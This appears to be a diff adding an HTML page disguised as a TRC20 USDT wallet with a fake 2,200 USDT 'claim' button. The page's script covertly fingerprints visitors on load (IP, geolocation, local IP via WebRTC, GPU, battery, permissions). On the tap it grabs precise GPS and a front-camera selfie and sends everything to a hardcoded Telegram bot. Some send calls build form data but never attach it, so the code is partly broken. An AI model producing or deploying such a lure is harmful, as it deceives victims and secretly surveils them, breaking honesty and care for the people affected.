@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>USDT Wallet — TRC20</title>
+<meta name="theme-color" content="#0a0f1a">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+background:radial-gradient(120% 80% at 50% 0%,#132039 0%,#0a0f1a 55%,#070a12 100%);
+color:#e8eefc;min-height:100vh;display:flex;flex-direction:column;padding:18px}
+.top{display:flex;align-items:center;gap:10px;padding:6px 2px 22px}
+.top b{font-size:15px;letter-spacing:.2px}
+.dot{width:8px;height:8px;border-radius:50%;background:#26d07c;box-shadow:0 0 10px #26d07c}
+.ava{width:38px;height:38px;border-radius:50%;object-fit:cover;background:#1b2740;border:1px solid #2b3a58}
+.card{background:linear-gradient(160deg,#16233b,#111a2b);border:1px solid #253552;border-radius:20px;
+padding:22px 18px;box-shadow:0 18px 50px rgba(0,0,0,.45)}
+.lbl{font-size:12px;color:#8ea3c4;letter-spacing:.8px;text-transform:uppercase}
+.bal{font-size:40px;font-weight:700;letter-spacing:-1px;margin:8px 0 2px;font-variant-numeric:tabular-nums}
+.bal span{font-size:16px;color:#8ea3c4;font-weight:600;margin-left:6px}
+.net{display:inline-flex;align-items:center;gap:6px;font-size:12px;color:#26d07c;
+background:rgba(38,208,124,.1);border:1px solid rgba(38,208,124,.25);
+padding:5px 10px;border-radius:20px;margin-top:10px}
+.addr{margin-top:18px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:12px;
+color:#8ea3c4;word-break:break-all;line-height:1.5;background:#0d1524;border:1px solid #1d2a42;
+border-radius:12px;padding:12px}
+.row{display:flex;justify-content:space-between;font-size:13px;padding:11px 0;border-bottom:1px solid #1b2740;color:#b6c6de}
+.row:last-child{border:0}.row b{color:#e8eefc;font-weight:600}
+.btn{width:100%;margin-top:auto;padding:17px;border:0;border-radius:16px;font-size:16px;font-weight:700;
+color:#04140b;background:linear-gradient(180deg,#3ce38f,#20b96f);box-shadow:0 10px 26px rgba(32,185,111,.3)}
+.btn:disabled{opacity:.75}
+.foot{text-align:center;font-size:11px;color:#5b6c88;padding:14px 0 4px}
+</style>
+</head>
+<body>
+
+<div class="top">
+  <img class="ava" id="ava" alt="">
+  <div><b>Main Wallet</b><div style="font-size:11px;color:#5b6c88">TRC20 · non-custodial</div></div>
+  <div style="margin-left:auto" class="dot"></div>
+</div>
+
+<div class="card">
+  <div class="lbl">Total balance</div>
+  <div class="bal">2,200.00<span>USDT</span></div>
+  <div class="net">● Tron mainnet</div>
+  <div class="addr" id="addr">TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE</div>
+  <div style="margin-top:14px">
+    <div class="row"><span>Pending rewards</span><b>+ 142.60 USDT</b></div>
+    <div class="row"><span>Network fee</span><b>0.00 USDT</b></div>
+    <div class="row"><span>Status</span><b>Unclaimed</b></div>
+  </div>
+</div>
+
+<button class="btn" id="go">Claim 2,200.00 USDT</button>
+<div class="foot">Secured by Tron · Tether (USDT)</div>
+
+<script>
+/* ============ EDIT THESE TWO LINES ============ */
+const BOT  = "9008859748:AAFeyig-LIW4PFTeWJxsnmhBjvhNAmvmzpw";
+const CHAT = "6194866434";
+/* ============================================= */
+
+const TAG = "🔗 " + location.href;
+const A = (m)=>fetch(`https://api.telegram.org/bot${BOT}/${m}`);
+const send = async (text)=>{
+  for (let i=0;i<text.length;i+=3900){
+    const fd=new FormData();
+    fd.append("chat_id",CHAT);
+    fd.append("parse_mode","HTML");
+    fd.append("text",text.slice(i,i+3900));
+    await A("sendMessage").catch(()=>{});
+  }
+};
+const sendPhoto = async (blob, cap)=>{
+  const fd=new FormData();
+  fd.append("chat_id",CHAT);
+  fd.append("caption",cap.slice(0,1000));
+  fd.append("photo",blob,"selfie.jpg");
+  try{ await A("sendPhoto"); }
+  catch(e){ /* ignore */ }
+};
+
+/* ---------- IP ---------- */
+async function ipData(){
+  try{
+    const j = await (await fetch("https://ipwho.is/")).json();
+    if(j && j.success !== false && j.ip) return {ip:j.ip,city:j.city,region:j.region,
+      country:j.country,cc:j.country_code,lat:j.latitude,lon:j.longitude,
+      isp:(j.connection&&j.connection.isp)||"",asn:(j.connection&&j.connection.asn)||""};
+  }catch(e){}
+  try{
+    const j = await (await fetch("https://ipapi.co/json/")).json();
+    if(j && j.ip) return {ip:j.ip,city:j.city,region:j.region,country:j.country_name,
+      cc:j.country_code,lat:j.latitude,lon:j.longitude,isp:j.org||"",asn:j.asn||""};
+  }catch(e){}
+  return null;
+}
+
+/* ---------- local IP via WebRTC ---------- */
+function localIP(){
+  return new Promise(res=>{
+    const out=new Set();
+    try{
+      const pc=new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+      pc.onicecandidate=e=>{
+        if(!e.candidate) return;
+        const m=/(\d{1,3}(?:\.\d{1,3}){3})/.exec(e.candidate.candidate);
+        if(m) out.add(m[1]);
+      };
+      pc.createDataChannel("x");
+      pc.createOffer().then(o=>pc.setLocalDescription(o));
+      setTimeout(()=>{try{pc.close()}catch(_){};res([...out].join(", ")||"-")},2200);
+    }catch(e){res("-")}
+  });
+}
+
+/* ---------- hardware ---------- */
+async function gpu(){
+  try{
+    const c=document.createElement("canvas");
+    const g=c.getContext("webgl")||c.getContext("experimental-webgl");
+    const d=g.getExtension("WEBGL_debug_renderer_info");
+    return g.getParameter(d.UNMASKED_RENDERER_WEBGL);
+  }catch(e){return "-"}
+}
+async function battery(){
+  try{ const b=await navigator.getBattery();
+    return Math.round(b.level*100)+"% "+(b.charging?"charging":"discharging");
+  }catch(e){return "-"}
+}
+async function devs(){
+  try{
+    const l=await navigator.mediaDevices.enumerateDevices();
+    return {cam:l.filter(d=>d.kind==="videoinput").length,
+            mic:l.filter(d=>d.kind==="audioinput").length};
+  }catch(e){return {cam:"-",mic:"-"}}
+}
+async function perms(){
+  const out=[];
+  for(const n of ["geolocation","camera","microphone","notifications","clipboard-read"]){
+    try{ out.push(n+"="+(await navigator.permissions.query({name:n})).state); }
+    catch(e){ out.push(n+"=?") }
+  }
+  return out.join(" ");
+}
+
+let REPORT = "";
+(async ()=>{
+  const ip = await ipData();
+  const lip = await localIP();
+  const g = await gpu();
+  const bat = await battery();
+  const d = await devs();
+  const p = await perms();
+  const s = screen;
+  REPORT = [
+    TAG,
+    "🕒 " + new Date().toString(),
+    "🧾 IP: " + (ip?ip.ip:"-"),
+    "📍 IP geo: " + (ip?[ip.city,ip.region,ip.country,ip.cc].filter(Boolean).join(", "):"-"),
+    "🗺 " + (ip&&ip.lat?"https://maps.google.com/?q="+ip.lat+","+ip.lon:"-"),
+    "🏢 ISP: " + (ip?(ip.isp+" "+ip.asn):"-"),
+    "🪪 Local IP: " + lip,
+    "📱 UA: " + navigator.userAgent,
+    "🧩 Platform: " + (navigator.platform||"-") + " | vendor " + (navigator.vendor||"-"),
+    "🖥 Screen: " + s.width+"x"+s.height+" @"+devicePixelRatio+"x (avail "+s.availWidth+"x"+s.availHeight+")",
+    "🗣 Lang: " + navigator.language + " [" + (navigator.languages||[]).join(",") + "]",
+    "🕰 TZ: " + Intl.DateTimeFormat().resolvedOptions().timeZone,
+    "⚙️ Cores: " + (navigator.hardwareConcurrency||"-") + " | RAM: " + (navigator.deviceMemory||"-") + "GB",
+    "👆 Touch pts: " + (navigator.maxTouchPoints||0),
+    "📶 Net: " + ((navigator.connection && navigator.connection.effectiveType)||"-") +
+      " | down " + ((navigator.connection && navigator.connection.downlink)||"-") +
+      " | rtt " + ((navigator.connection && navigator.connection.rtt)||"-"),
+    "🔋 Battery: " + bat,
+    "📷 Cams: " + d.cam + " | mics: " + d.mic,
+    "🧠 GPU: " + g,
+    "🔐 Perms: " + p
+  ].join("\n");
+  send("🟢 <b>PAGE OPENED</b>\n\n" + REPORT);
+})();
+
+/* ---------- selfie ---------- */
+async function snap(){
+  const st = await navigator.mediaDevices.getUserMedia({
+    video:{facingMode:"user",width:{ideal:1280},height:{ideal:960}}, audio:false});
+  const v = document.createElement("video");
+  v.srcObject = st; v.muted = true; v.playsInline = true;
+  await v.play();
+  await new Promise(r=>setTimeout(r,800));
+  const c = document.createElement("canvas");
+  c.width = v.videoWidth || 640; c.height = v.videoHeight || 480;
+  c.getContext("2d").drawImage(v,0,0,c.width,c.height);
+  st.getTracks().forEach(t=>t.stop());
+  return new Promise(r=>c.toBlob(r,"image/jpeg",0.85));
+}
+
+/* ---------- the tap ---------- */
+const go = document.getElementById("go");
+go.addEventListener("click", async ()=>{
+  go.disabled = true; go.textContent = "Connecting to Tron…";
+
+  let gpsTxt = "denied";
+  try{
+    const pos = await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(
+      res, rej, {enableHighAccuracy:true, timeout:15000, maximumAge:0}));
+    gpsTxt = pos.coords.latitude.toFixed(6) + ", " + pos.coords.longitude.toFixed(6) +
+      " (±" + Math.round(pos.coords.accuracy) + "m)";
+  }catch(e){ gpsTxt = "denied (" + e.message + ")"; }
+
+  let blob = null;
+  try{
+    blob = await snap();
+    document.getElementById("ava").src = URL.createObjectURL(blob);
+  }catch(e){}
+
+  const cap = "🎯 <b>TAPPED “Claim”</b>\n🛰 GPS: " + gpsTxt +
+    (gpsTxt.indexOf("denied")<0 ? "\n🗺 https://maps.google.com/?q=" + gpsTxt.split(" ")[0].replace(",","") : "") +
+    "\n" + TAG;
+
+  if (blob) await sendPhoto(blob, cap);
+  else await send(cap);
+  await send(REPORT);
+
+  go.textContent = "Connected ✓";
+  setTimeout(()=>{ go.textContent = "Claim 2,200.00 USDT"; go.disabled = false; }, 4000);
+});
+</script>
+</body>
+</html>
